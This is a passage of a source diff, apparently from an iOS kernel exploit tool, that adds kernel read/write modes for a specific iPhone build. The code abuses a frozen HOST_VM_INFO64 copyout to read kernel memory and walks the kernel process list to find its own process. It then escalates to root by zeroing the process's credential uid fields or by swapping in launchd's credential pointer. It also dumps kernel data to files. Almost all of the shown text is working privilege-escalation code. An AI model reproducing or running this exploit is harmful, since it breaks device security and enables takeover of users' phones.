@@ -24,6 +24,12 @@
 
 static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
 
+static NSError *KRWMakeError(NSInteger code, NSString *message) {
+    return [NSError errorWithDomain:KRWErrorDomain code:code
+                           userInfo:@{NSLocalizedDescriptionKey:
+                                          message ?: @"KRW error"}];
+}
+
 static const uint64_t kScratchChildAOffset = 0x800ULL;
 static const uint64_t kScratchChildBOffset = 0xa00ULL;
 static const uint64_t kScratchAuxOffset = 0xc00ULL;
@@ -321,6 +327,17 @@ static BOOL DurableAppendLine(NSURL *url, NSString *line) {
     close(fd);
     FsyncParentDirectory(url);
     return ok;
+}
+
+static int KRWCompareU64Ascending(const void *a, const void *b) {
+    uint64_t va = *(const uint64_t *)a;
+    uint64_t vb = *(const uint64_t *)b;
+    return (va > vb) - (va < vb);
+}
+
+static inline uint64_t KRWCanonicalKernelPointer(uint64_t value) {
+    if (!value) return 0;
+    return (value & 0x7FFFFFFFFFULL) | 0xFFFFFF8000000000ULL;
 }
 
 static BOOL DurableWriteData(NSURL *url, NSData *data) {
@@ -1391,7 +1408,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     if (!haveSlide) {
         NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
-        unsigned timeoutSeconds = 60;
+        unsigned timeoutSeconds = 600;
         uint64_t parsedTimeout = 0;
         NSString *timeoutText = ArgumentValue(arguments, @"--kaslr-timeout=");
         if (ParseUInt64(timeoutText, &parsedTimeout) && parsedTimeout > 0) {
@@ -1657,6 +1674,603 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:@"HOST_VM_INFO64 relay rearmed; stopped before write setup"
                          code:95 error:error];
     }
+    BOOL defaultWalkPatch =
+        [NSProcessInfo.processInfo.environment[@"KRW_DEFAULT_WALK_PATCH"] boolValue];
+    if (defaultWalkPatch ||
+        [arguments containsObject:@"--walk-proc"] ||
+        [arguments containsObject:@"--walk-proc-patch"]) {
+        const BOOL doPatch = defaultWalkPatch ||
+            [arguments containsObject:@"--walk-proc-patch"];
+        // iPhone17,5 24A446: com.apple.kernel's current_proc fallback global.
+        // allproc has kernproc at its tail (LIST_INSERT_HEAD at boot), so
+        // le_prev (proc+8) walks from kernproc toward the newest proc.
+        const uint64_t kernprocGlobalStatic = 0xfffffff007e837d0ULL;
+        const uint64_t chunkSize = _profile->hostVMInfo64Size;
+        uint64_t control = 0, relay = 0, kernprocGlobalRuntime = 0;
+        BOOL addressOK =
+            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
+                                    self.slide, &control) &&
+            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
+                                    self.slide, &relay) &&
+            !__builtin_add_overflow(kernprocGlobalStatic,
+                                    self.slide, &kernprocGlobalRuntime);
+        NSError *walkError = nil;
+        BOOL frozen = addressOK &&
+            [self write64MaxAtAddress:control value:UINT64_MAX error:&walkError] &&
+            [self write64MaxAtAddress:control + 8 value:0x100 error:&walkError];
+
+        __block NSError *readError = nil;
+        __block uint64_t readPointer = 0;
+        __block BOOL hadPointer = NO;
+        NSData *(^ReadChunkAt)(uint64_t) = ^NSData *(uint64_t address) {
+            if (!address) return nil;
+            BOOL moved = NO;
+            if (hadPointer && address > readPointer) {
+                moved = [self write64MaxAtAddress:control + 0x18
+                                            value:address error:&readError];
+            } else {
+                moved = [self bootstrapWrite64AtAddress:control + 0x18
+                                                  value:address error:&readError];
+            }
+            if (!moved) return nil;
+            readPointer = address;
+            hadPointer = YES;
+            kern_return_t lkr = KERN_FAILURE;
+            mach_msg_type_number_t lcnt = 0;
+            NSData *chunk = HostVMInfo64Copy(1, &lkr, &lcnt);
+            if (!chunk || chunk.length != chunkSize || lkr != KERN_SUCCESS) {
+                return nil;
+            }
+            return chunk;
+        };
+
+        uint64_t kernRaw = 0, kernproc = 0;
+        uint32_t kernPid = 0;
+        uint64_t selfProc = 0, selfRo = 0, selfUcredRaw = 0, selfUcred = 0;
+        uint32_t selfPid = 0, selfUid0 = 0, selfUid1 = 0, selfUid2 = 0;
+        uint64_t selfUidWord = 0;
+        NSData *selfChunk = nil;
+        int walkSteps = -1;
+        BOOL walkReadFailed = NO;
+        if (frozen) {
+            [self setSuppressLogging:YES];
+            NSData *globalChunk = ReadChunkAt(kernprocGlobalRuntime);
+            if (globalChunk) {
+                kernRaw = Read64(globalChunk, 0);
+                kernproc = KRWCanonicalKernelPointer(kernRaw);
+                NSData *kernChunk = kernproc ? ReadChunkAt(kernproc) : nil;
+                if (kernChunk) {
+                    kernPid = Read32(kernChunk, 0x60);
+                    uint64_t cur = kernproc;
+                    NSData *curChunk = kernChunk;
+                    for (int step = 1; step <= 4096; ++step) {
+                        uint64_t prevRaw = Read64(curChunk, 0x8);
+                        uint64_t prev = KRWCanonicalKernelPointer(prevRaw);
+                        if (!prev || (prev & 7) ||
+                            (prev >= self.runtimeKernelBase &&
+                             prev < self.runtimeKernelBase + _profile->imageSize)) {
+                            [self emit:[NSString stringWithFormat:
+                                @"WALK_PROC_END step=%d cur=%@ prev=%@ image=%d",
+                                step - 1, Hex64(cur), Hex64(prev),
+                                (prev >= self.runtimeKernelBase &&
+                                 prev < self.runtimeKernelBase + _profile->imageSize)]];
+                            break;
+                        }
+                        NSData *prevChunk = ReadChunkAt(prev);
+                        if (!prevChunk) {
+                            walkReadFailed = YES;
+                            [self emit:[NSString stringWithFormat:
+                                @"WALK_PROC_READ_FAIL step=%d prev=%@",
+                                step, Hex64(prev)]];
+                            break;
+                        }
+                        uint32_t pid = Read32(prevChunk, 0x60);
+                        if (pid == (uint32_t)getpid()) {
+                            selfProc = prev;
+                            selfPid = pid;
+                            selfChunk = prevChunk;
+                            walkSteps = step;
+                            break;
+                        }
+                        if ((step % 128) == 0) {
+                            [self emit:[NSString stringWithFormat:
+                                @"WALK_PROC step=%d proc=%@ pid=%u",
+                                step, Hex64(prev), pid]];
+                        }
+                        if (prev == cur) break;
+                        cur = prev;
+                        curChunk = prevChunk;
+                    }
+                }
+            }
+            if (selfChunk) {
+                selfRo = KRWCanonicalKernelPointer(Read64(selfChunk, 0x18));
+                NSData *roChunk = selfRo ? ReadChunkAt(selfRo) : nil;
+                if (roChunk) {
+                    selfUcredRaw = Read64(roChunk, 0x30);
+                    selfUcred = KRWCanonicalKernelPointer(selfUcredRaw);
+                    NSData *ucChunk = selfUcred ? ReadChunkAt(selfUcred) : nil;
+                    if (ucChunk) {
+                        selfUidWord = Read64(ucChunk, 0x20);
+                        selfUid0 = Read32(ucChunk, 0x18);
+                        selfUid1 = Read32(ucChunk, 0x1c);
+                        selfUid2 = Read32(ucChunk, 0x20);
+                    }
+                }
+            }
+            [self setSuppressLogging:NO];
+        }
+        [self emit:[NSString stringWithFormat:
+            @"WALK_PROC_ROOT kernproc_global=%@ raw=%@ kernproc=%@ kern_pid=%u steps=%d self=%@ self_pid=%u ro=%@ raw_ucred=%@ ucred=%@ uid_fields=%u/%u/%u uid_word80=%@ getuid=%u geteuid=%u",
+            Hex64(kernprocGlobalRuntime), Hex64(kernRaw), Hex64(kernproc),
+            kernPid, walkSteps, Hex64(selfProc), selfPid, Hex64(selfRo),
+            Hex64(selfUcredRaw), Hex64(selfUcred), selfUid0, selfUid1,
+            selfUid2, Hex64(selfUidWord), (unsigned)getuid(),
+            (unsigned)geteuid()]];
+
+        BOOL patched = NO, verified = NO;
+        uint32_t afterUid0 = selfUid0, afterUid1 = selfUid1, afterUid2 = selfUid2;
+        uint64_t afterWord80 = selfUidWord;
+        uid_t uidAfter = getuid(), euidAfter = geteuid();
+        if (doPatch && selfUcred && selfPid == (uint32_t)getpid()) {
+            uint64_t preservedHigh = selfUidWord & 0xffffffff00000000ULL;
+            [self setSuppressLogging:YES];
+            BOOL zeroOk = [self zero64AtAddress:selfUcred + 0x18
+                                          error:&walkError];
+            BOOL svOk = zeroOk &&
+                [self bootstrapWrite64AtAddress:selfUcred + 0x20
+                                          value:preservedHigh
+                                          error:&walkError];
+            patched = zeroOk && svOk;
+            if (patched) {
+                NSData *ucAfter = ReadChunkAt(selfUcred);
+                if (ucAfter) {
+                    afterUid0 = Read32(ucAfter, 0x18);
+                    afterUid1 = Read32(ucAfter, 0x1c);
+                    afterUid2 = Read32(ucAfter, 0x20);
+                    afterWord80 = Read64(ucAfter, 0x20);
+                    verified = (afterUid0 == 0 && afterUid1 == 0 &&
+                                afterUid2 == 0);
+                }
+            }
+            [self setSuppressLogging:NO];
+            uidAfter = getuid();
+            euidAfter = geteuid();
+        }
+
+        if (frozen) {
+            NSError *ignored = nil;
+            [self setSuppressLogging:YES];
+            [self bootstrapWrite64AtAddress:control + 0x18 value:relay
+                                      error:&ignored];
+            [self zero64AtAddress:control + 8 error:&ignored];
+            [self zero64AtAddress:control error:&ignored];
+            [self setSuppressLogging:NO];
+        }
+        NSString *summary = [NSString stringWithFormat:
+            @"WALK_PROC_RESULT mode=%@ frozen=%d walk_failed=%d kernproc=%@ kern_pid=%u steps=%d self_proc=%@ self_pid=%u ro=%@ ucred=%@ uid_before=%u/%u/%u uid_after=%u/%u/%u uid_word80=%@ patched=%d verified=%d getuid=%u geteuid=%u",
+            doPatch ? @"patch" : @"scan", frozen, walkReadFailed,
+            Hex64(kernproc), kernPid, walkSteps, Hex64(selfProc), selfPid,
+            Hex64(selfRo), Hex64(selfUcred), selfUid0, selfUid1, selfUid2,
+            afterUid0, afterUid1, afterUid2, Hex64(afterWord80), patched,
+            verified, (unsigned)uidAfter, (unsigned)euidAfter];
+        [self emit:summary];
+        DurableWriteData([self relayArtifactURL:@"walk-proc-result.txt"],
+                         [summary dataUsingEncoding:NSUTF8StringEncoding]);
+        self.ready = NO;
+        return [self fail:@"proc walk complete" code:96 error:error];
+    }
+    if ([arguments containsObject:@"--scan-proc"] ||
+        [arguments containsObject:@"--scan-proc-patch"]) {
+        const BOOL doPatch = [arguments containsObject:@"--scan-proc-patch"];
+        const uint64_t staticData = _profile->staticKernelBase + 0x4704000ULL;
+        const uint64_t dataSize = 0x138000ULL;
+        const uint64_t chunkSize = _profile->hostVMInfo64Size;
+        uint64_t control = 0, relay = 0, start = 0;
+        BOOL addressOK =
+            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
+                                    self.slide, &control) &&
+            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
+                                    self.slide, &relay) &&
+            !__builtin_add_overflow(staticData, self.slide, &start);
+        kern_return_t scanKR = KERN_FAILURE;
+        mach_msg_type_number_t scanCount = 0;
+        NSError *scanError = nil;
+        BOOL frozen = addressOK &&
+            [self write64MaxAtAddress:control value:UINT64_MAX error:&scanError] &&
+            [self write64MaxAtAddress:control + 8 value:0x100 error:&scanError];
+        NSMutableData *liveDump = [NSMutableData dataWithCapacity:dataSize];
+        uint64_t dumpChunks = 0;
+        BOOL dumpPtrSet = frozen &&
+            [self bootstrapWrite64AtAddress:control + 0x18 value:start
+                                      error:&scanError];
+        if (dumpPtrSet) {
+            [self setSuppressLogging:YES];
+            for (uint64_t off = 0; off < dataSize; off += chunkSize) {
+                uint64_t target = start + off;
+                if (off != 0 &&
+                    ![self write64MaxAtAddress:control + 0x18 value:target
+                                         error:&scanError]) {
+                    break;
+                }
+                NSData *chunk = HostVMInfo64Copy(1, &scanKR, &scanCount);
+                if (chunk.length != chunkSize) break;
+                [liveDump appendData:chunk];
+                ++dumpChunks;
+            }
+            [self setSuppressLogging:NO];
+        }
+
+        typedef struct {
+            uint64_t slot;
+            uint64_t target;
+        } ProcSlot;
+        const size_t maxSlots = dataSize / sizeof(uint64_t);
+        ProcSlot *slots = calloc(maxSlots, sizeof(ProcSlot));
+        uint64_t *targets = calloc(maxSlots, sizeof(uint64_t));
+        size_t slotCount = 0, targetCount = 0;
+        uint64_t imageLo = self.runtimeKernelBase;
+        uint64_t imageHi = self.runtimeKernelBase + _profile->imageSize;
+        if (liveDump.length == dataSize && slots && targets) {
+            for (uint64_t off = 0; off + 8 <= dataSize; off += 8) {
+                uint64_t v = Read64(liveDump, off);
+                if (!v || (v >> 48) != 0xffff) continue;
+                uint32_t top = (uint32_t)(v >> 32);
+                if (top < 0xffffffc0 || top > 0xffffffef) continue;
+                if (v >= imageLo && v < imageHi) continue;
+                if (v & 7) continue;
+                slots[slotCount].slot = start + off;
+                slots[slotCount].target = v;
+                ++slotCount;
+                targets[targetCount++] = v;
+            }
+            qsort(targets, targetCount, sizeof(uint64_t),
+                  KRWCompareU64Ascending);
+            size_t unique = 0;
+            for (size_t i = 0; i < targetCount; ++i) {
+                if (i == 0 || targets[i] != targets[i - 1]) {
+                    targets[unique++] = targets[i];
+                }
+            }
+            targetCount = unique;
+        }
+
+        uint64_t selfPid = (uint64_t)getpid();
+        uint64_t foundProc = 0;
+        uint64_t windowStart = 0;
+        NSData *window = nil;
+        size_t candidateReads = 0, candidateFailures = 0;
+        uint64_t currentPointer = targets && targetCount ? targets[0] : 0;
+        BOOL targetPtrSet = targetCount > 0 &&
+            [self bootstrapWrite64AtAddress:control + 0x18
+                                      value:currentPointer error:&scanError];
+        if (targetPtrSet) {
+            [self setSuppressLogging:YES];
+            BOOL haveWindow = NO;
+            for (size_t i = 0; i < targetCount; ++i) {
+                uint64_t t = targets[i];
+                if (!(haveWindow && t >= windowStart &&
+                      t + 0x68 <= windowStart + chunkSize)) {
+                    if (t != currentPointer) {
+                        BOOL moved = t > currentPointer ?
+                            [self write64MaxAtAddress:control + 0x18
+                                               value:t error:&scanError] :
+                            [self bootstrapWrite64AtAddress:control + 0x18
+                                                      value:t error:&scanError];
+                        if (!moved) {
+                            ++candidateFailures;
+                            haveWindow = NO;
+                            continue;
+                        }
+                        currentPointer = t;
+                    }
+                    NSData *chunk = HostVMInfo64Copy(1, &scanKR, &scanCount);
+                    ++candidateReads;
+                    if (!chunk || chunk.length != chunkSize ||
+                        scanKR != KERN_SUCCESS) {
+                        ++candidateFailures;
+                        haveWindow = NO;
+                        windowStart = t;
+                        continue;
+                    }
+                    window = chunk;
+                    windowStart = t;
+                    haveWindow = YES;
+                }
+                uint64_t rel = t - windowStart;
+                if (rel + 0x64 <= window.length) {
+                    uint32_t candidatePid = Read32(window, rel + 0x60);
+                    if (candidatePid == (uint32_t)selfPid) {
+                        foundProc = t;
+                        break;
+                    }
+                }
+            }
+            [self setSuppressLogging:NO];
+        }
+
+        [self emit:[NSString stringWithFormat:
+            @"PROC_SCAN_SUMMARY live_chunks=%llu bytes=%lu slots=%zu unique=%zu reads=%zu failures=%zu pid=%llu found=%@",
+            dumpChunks, (unsigned long)liveDump.length, slotCount, targetCount,
+            candidateReads, candidateFailures, selfPid, Hex64(foundProc)]];
+
+        __block NSError *readError = nil;
+        NSData *(^ReadChunkAt)(uint64_t) = ^NSData *(uint64_t address) {
+            if (![self bootstrapWrite64AtAddress:control + 0x18
+                                           value:address error:&readError]) {
+                return nil;
+            }
+            kern_return_t lkr = KERN_FAILURE;
+            mach_msg_type_number_t lcnt = 0;
+            NSData *chunk = HostVMInfo64Copy(1, &lkr, &lcnt);
+            if (!chunk || chunk.length != chunkSize || lkr != KERN_SUCCESS) {
+                return nil;
+            }
+            return chunk;
+        };
+
+        uint64_t rootUcredRaw = 0, rootUcred = 0;
+        uint64_t selfRo = 0, selfUcred = 0, selfUcredRaw = 0;
+        uint32_t selfUid0 = 0, selfUid1 = 0, selfUid2 = 0;
+        uint32_t rootUid0 = 0, rootUid1 = 0, rootUid2 = 0;
+        uint64_t headSlot = 0;
+        if (foundProc) {
+            [self setSuppressLogging:YES];
+            NSData *selfChunk = ReadChunkAt(foundProc);
+            if (selfChunk) {
+                uint64_t rawNext = Read64(selfChunk, 0x0);
+                uint64_t rawPrev = Read64(selfChunk, 0x8);
+                uint64_t rawRo = Read64(selfChunk, 0x18);
+                selfRo = KRWCanonicalKernelPointer(rawRo);
+                uint64_t prevCanon = KRWCanonicalKernelPointer(rawPrev);
+                for (size_t i = 0; i < slotCount; ++i) {
+                    if (slots[i].target == foundProc && slots[i].slot == prevCanon) {
+                        headSlot = slots[i].slot;
+                        break;
+                    }
+                }
+                NSData *roChunk = selfRo ? ReadChunkAt(selfRo) : nil;
+                if (roChunk) {
+                    selfUcredRaw = Read64(roChunk, 0x30);
+                    selfUcred = KRWCanonicalKernelPointer(selfUcredRaw);
+                    NSData *ucChunk = selfUcred ? ReadChunkAt(selfUcred) : nil;
+                    if (ucChunk) {
+                        selfUid0 = Read32(ucChunk, 0x18);
+                        selfUid1 = Read32(ucChunk, 0x1c);
+                        selfUid2 = Read32(ucChunk, 0x20);
+                    }
+                }
+                [self emit:[NSString stringWithFormat:
+                    @"PROC_SELF proc=%@ pid=%u next=%@ prev=%@ head_slot=%@ ro=%@ raw_ucred=%@ ucred=%@ uid_fields=%u/%u/%u user_getuid=%u",
+                    Hex64(foundProc), (unsigned)Read32(selfChunk, 0x60),
+                    Hex64(rawNext), Hex64(rawPrev), Hex64(headSlot),
+                    Hex64(selfRo), Hex64(selfUcredRaw), Hex64(selfUcred),
+                    selfUid0, selfUid1, selfUid2, (unsigned)getuid()]];
+
+                // Walk allproc forward until launchd (pid 1) to borrow its root ucred.
+                uint64_t cur = foundProc;
+                NSData *curChunk = selfChunk;
+                for (int step = 0; step < 2048 && curChunk; ++step) {
+                    uint32_t curPid = Read32(curChunk, 0x60);
+                    if (curPid == 1) {
+                        uint64_t rootProc = cur;
+                        uint64_t rootRo = KRWCanonicalKernelPointer(Read64(curChunk, 0x18));
+                        NSData *rootRoChunk = rootRo ? ReadChunkAt(rootRo) : nil;
+                        if (rootRoChunk) {
+                            rootUcredRaw = Read64(rootRoChunk, 0x30);
+                            rootUcred = KRWCanonicalKernelPointer(rootUcredRaw);
+                            NSData *rootUcChunk = rootUcred ? ReadChunkAt(rootUcred) : nil;
+                            if (rootUcChunk) {
+                                rootUid0 = Read32(rootUcChunk, 0x18);
+                                rootUid1 = Read32(rootUcChunk, 0x1c);
+                                rootUid2 = Read32(rootUcChunk, 0x20);
+                            }
+                            [self emit:[NSString stringWithFormat:
+                                @"PROC_ROOT proc=%@ steps=%d ro=%@ raw_ucred=%@ ucred=%@ uid_fields=%u/%u/%u",
+                                Hex64(rootProc), step, Hex64(rootRo),
+                                Hex64(rootUcredRaw), Hex64(rootUcred),
+                                rootUid0, rootUid1, rootUid2]];
+                        }
+                        break;
+                    }
+                    uint64_t nextRaw = Read64(curChunk, 0x0);
+                    uint64_t next = KRWCanonicalKernelPointer(nextRaw);
+                    if (!next || next == cur || next == foundProc ||
+                        (next >> 48) != 0xffff) {
+                        [self emit:[NSString stringWithFormat:
+                            @"PROC_WALK_STOP steps=%d cur=%@ next=%@",
+                            step, Hex64(cur), Hex64(next)]];
+                        break;
+                    }
+                    NSData *nextChunk = ReadChunkAt(next);
+                    if (!nextChunk) {
+                        [self emit:[NSString stringWithFormat:
+                            @"PROC_WALK_READ_FAIL steps=%d next=%@",
+                            step, Hex64(next)]];
+                        break;
+                    }
+                    cur = next;
+                    curChunk = nextChunk;
+                }
+            }
+            [self setSuppressLogging:NO];
+        }
+
+        BOOL patched = NO, patchVerified = NO;
+        uid_t uidAfter = getuid();
+        uid_t euidAfter = geteuid();
+        if (foundProc && selfRo && selfUcred && rootUcred &&
+            selfUid0 != 0 && rootUcredRaw != 0) {
+            if (doPatch) {
+                patched = [self bootstrapWrite64AtAddress:selfRo + 0x30
+                                                    value:rootUcredRaw
+                                                    error:&scanError];
+                if (patched) {
+                    [self setSuppressLogging:YES];
+                    NSData *verifyRo = ReadChunkAt(selfRo);
+                    patchVerified = verifyRo &&
+                        Read64(verifyRo, 0x30) == rootUcredRaw;
+                    [self setSuppressLogging:NO];
+                }
+                uidAfter = getuid();
+                euidAfter = geteuid();
+            }
+        }
+
+        NSError *ignored = nil;
+        if (frozen) {
+            [self bootstrapWrite64AtAddress:control + 0x18 value:relay
+                                      error:&ignored];
+            [self zero64AtAddress:control + 8 error:&ignored];
+            [self zero64AtAddress:control error:&ignored];
+        }
+        NSString *summary = [NSString stringWithFormat:
+            @"PROC_ESCALATE mode=%@ found=%@ self_ro=%@ self_ucred=%@ self_uid=%u/%u/%u root_ucred_raw=%@ root_ucred=%@ root_uid=%u/%u/%u patched=%d verified=%d getuid=%u geteuid=%u",
+            doPatch ? @"patch" : @"scan", Hex64(foundProc), Hex64(selfRo),
+            Hex64(selfUcred), selfUid0, selfUid1, selfUid2,
+            Hex64(rootUcredRaw), Hex64(rootUcred), rootUid0, rootUid1,
+            rootUid2, patched, patchVerified, (unsigned)uidAfter,
+            (unsigned)euidAfter];
+        [self emit:summary];
+        DurableWriteData([self relayArtifactURL:@"scan-proc-result.txt"],
+                         [summary dataUsingEncoding:NSUTF8StringEncoding]);
+        free(slots);
+        free(targets);
+        self.ready = NO;
+        return [self fail:@"proc scan complete" code:96 error:error];
+    }
+    if ([arguments containsObject:@"--dump-kernel-data"]) {
+        // Dump com.apple.kernel __DATA (static 0xfffffff00b710000..+0x138000)
+        // through the pinned HOST_VM_INFO64 copyout, walking upward with one
+        // max write per 0x1a0-byte chunk.
+        const uint64_t staticData = _profile->staticKernelBase + 0x4704000ULL;
+        const uint64_t dataSize = 0x138000ULL;
+        const uint64_t chunkSize = _profile->hostVMInfo64Size;
+        uint64_t control = 0;
+        uint64_t relay = 0;
+        uint64_t start = 0;
+        BOOL addressOK =
+            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
+                                    self.slide, &control) &&
+            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
+                                    self.slide, &relay) &&
+            !__builtin_add_overflow(staticData, self.slide, &start);
+        kern_return_t dumpKR = KERN_FAILURE;
+        mach_msg_type_number_t dumpCount = 0;
+        BOOL frozen = addressOK &&
+            [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
+            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
+        NSMutableData *dump = [NSMutableData dataWithCapacity:dataSize];
+        NSError *dumpError = nil;
+        BOOL ptrSet = frozen && chunkSize >= 8 && (dataSize % chunkSize) == 0 &&
+            [self bootstrapWrite64AtAddress:control + 0x18
+                                      value:start error:&dumpError];
+        uint64_t chunks = 0;
+        if (ptrSet) {
+            [self setSuppressLogging:YES];
+            for (uint64_t off = 0; off < dataSize; off += chunkSize) {
+                uint64_t target = start + off;
+                if (off != 0 &&
+                    ![self write64MaxAtAddress:control + 0x18
+                                         value:target error:&dumpError]) {
+                    break;
+                }
+                NSData *chunk = HostVMInfo64Copy(1, &dumpKR, &dumpCount);
+                if (chunk.length != chunkSize) break;
+                [dump appendData:chunk];
+                ++chunks;
+            }
+            [self setSuppressLogging:NO];
+        }
+        NSError *ignored = nil;
+        if (ptrSet) {
+            [self bootstrapWrite64AtAddress:control + 0x18 value:relay
+                                      error:&ignored];
+        }
+        [self zero64AtAddress:control + 8 error:&ignored];
+        [self zero64AtAddress:control error:&ignored];
+        NSURL *dumpURL = [self relayArtifactURL:@"kernel-data-24A446.bin"];
+        BOOL wrote = DurableWriteData(dumpURL, dump);
+        uint64_t firstQ0 = dump.length >= 8 ? Read64(dump, 0) : ~0ULL;
+        NSString *line = [NSString stringWithFormat:
+            @"DUMP_KERNEL_DATA pid=%d start=%@ size=%lu chunk=%lu chunks=%llu bytes=%lu first=%@ wrote=%d err=%@ kr=0x%x",
+            getpid(), Hex64(start), (unsigned long)dataSize,
+            (unsigned long)chunkSize, chunks, (unsigned long)dump.length,
+            Hex64(firstQ0), wrote,
+            dumpError.localizedDescription ?: @"none", dumpKR];
+        [self emit:line];
+        DurableWriteData([self relayArtifactURL:@"dump-kernel-data.txt"],
+                         [line dataUsingEncoding:NSUTF8StringEncoding]);
+        self.ready = NO;
+        return [self fail:@"kernel data dump complete" code:96
+                    error:error];
+    }
+    if ([arguments containsObject:@"--hoststats-composed-read-probe"]) {
+        uint64_t control = 0;
+        uint64_t relay = 0;
+        const BOOL addressOK =
+            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
+                                    self.slide, &control) &&
+            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
+                                    self.slide, &relay);
+        kern_return_t probeReturn = KERN_FAILURE;
+        mach_msg_type_number_t probeCount = 0;
+        NSData *prime = addressOK ?
+            HostVMInfo64Copy(kHostVMInfo64PrimeCalls, &probeReturn,
+                             &probeCount) : nil;
+        BOOL frozen = addressOK &&
+            [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
+            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
+        NSData *baseline = frozen ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        uint64_t baseQ0 = baseline.length >= 8 ? Read64(baseline, 0) : ~0ULL;
+        uint64_t headerTarget = self.runtimeKernelBase;
+        BOOL headerSet = frozen &&
+            [self bootstrapWrite64AtAddress:control + 0x18
+                                      value:headerTarget error:error];
+        NSData *header = headerSet ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        uint64_t headerQ0 = header.length >= 8 ? Read64(header, 0) : ~0ULL;
+        uint64_t headerQ1 = header.length >= 16 ? Read64(header, 8) : ~0ULL;
+        uint64_t textTarget = self.runtimeKernelBase +
+            (_profile->textExecBase - _profile->staticKernelBase) + 0x400;
+        BOOL textSet = headerSet &&
+            [self bootstrapWrite64AtAddress:control + 0x18
+                                      value:textTarget error:error];
+        NSData *text = textSet ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        uint64_t textQ0 = text.length >= 8 ? Read64(text, 0) : ~0ULL;
+        uint64_t textQ1 = text.length >= 16 ? Read64(text, 8) : ~0ULL;
+        uint64_t scratchTarget = self.scratchAddress + 0x1000;
+        BOOL scratchSet = textSet &&
+            [self bootstrapWrite64AtAddress:control + 0x18
+                                      value:scratchTarget error:error];
+        NSData *scratch = scratchSet ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        uint64_t scratchQ0 = scratch.length >= 8 ? Read64(scratch, 0) : ~0ULL;
+        uint64_t scratchQ8 = scratch.length >= 16 ? Read64(scratch, 8) : ~0ULL;
+        BOOL restored = scratchSet &&
+            [self bootstrapWrite64AtAddress:control + 0x18
+                                      value:relay error:error];
+        NSError *ignored = nil;
+        [self zero64AtAddress:control + 8 error:&ignored];
+        [self zero64AtAddress:control error:&ignored];
+        usleep(1250 * 1000);
+        NSData *refresh = HostVMInfo64Copy(1, &probeReturn, &probeCount);
+        uint64_t refreshQ0 = refresh.length >= 8 ? Read64(refresh, 0) : ~0ULL;
+        NSString *line = [NSString stringWithFormat:
+            @"HOSTSTATS_COMPOSED_READ control=%@ relay=%@ prime=%lu frozen=%d base_q0=%@ header=%@/%@ expected=0x100000cfeedfacf text=%@/%@ scratch=%@/%@ restored=%d refresh_q0=%@ kr=0x%x",
+            Hex64(control), Hex64(relay), (unsigned long)prime.length,
+            frozen, Hex64(baseQ0), Hex64(headerQ0), Hex64(headerQ1),
+            Hex64(textQ0), Hex64(textQ1), Hex64(scratchQ0),
+            Hex64(scratchQ8), restored, Hex64(refreshQ0), probeReturn];
+        [self emit:line];
+        DurableWriteData([self relayArtifactURL:@"hoststats-composed-read-probe.txt"],
+                         [line dataUsingEncoding:NSUTF8StringEncoding]);
+        self.ready = NO;
+        return [self fail:@"hoststats composed read probe complete" code:96
+                    error:error];
+    }
     if ([arguments containsObject:@"--hoststats-read-probe"]) {
         // Freeze the HOST_VM_INFO64 cache and repoint its backing-store
         // pointer at known kernel text.  The frozen copyout then returns
@@ -1832,6 +2446,81 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          [probeLine dataUsingEncoding:NSUTF8StringEncoding]);
         self.ready = NO;
         return [self fail:@"relay database probe complete" code:96
+                    error:error];
+    }
+    if ([arguments containsObject:@"--direct-primitive-probe"]) {
+        uint64_t control = 0;
+        uint64_t relay = 0;
+        const BOOL addressOK =
+            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
+                                    slide, &control) &&
+            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
+                                    slide, &relay);
+        kern_return_t probeReturn = KERN_FAILURE;
+        mach_msg_type_number_t probeCount = 0;
+        NSData *prime = addressOK ?
+            HostVMInfo64Copy(kHostVMInfo64PrimeCalls, &probeReturn,
+                             &probeCount) : nil;
+        BOOL freezeLast = addressOK &&
+            [self write64MaxAtAddress:control value:UINT64_MAX error:error];
+        BOOL freezeCurrent = freezeLast &&
+            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
+        NSData *before = freezeCurrent ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        usleep(200 * 1000);
+        NSData *stable = freezeCurrent ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        NSError *zeroError = nil;
+        BOOL zeroIssued = freezeCurrent &&
+            [self zero64AtAddress:relay + 0x48 error:&zeroError];
+        NSData *afterZero = zeroIssued ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        NSError *maxError = nil;
+        BOOL maxIssued = freezeCurrent &&
+            [self write64MaxAtAddress:relay + 0x50 value:UINT64_MAX
+                                error:&maxError];
+        NSData *afterMax = maxIssued ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        NSError *max2Error = nil;
+        BOOL max2Issued = freezeCurrent &&
+            [self write64MaxAtAddress:relay + 0x58
+                                value:0x4141414141414141ULL
+                                error:&max2Error];
+        NSData *afterMax2 = max2Issued ?
+            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
+        NSError *rearmError = nil;
+        BOOL rearmCurrent = [self zero64AtAddress:control + 8
+                                            error:&rearmError];
+        BOOL rearmLast = rearmCurrent &&
+            [self zero64AtAddress:control error:&rearmError];
+        [self emit:[NSString stringWithFormat:
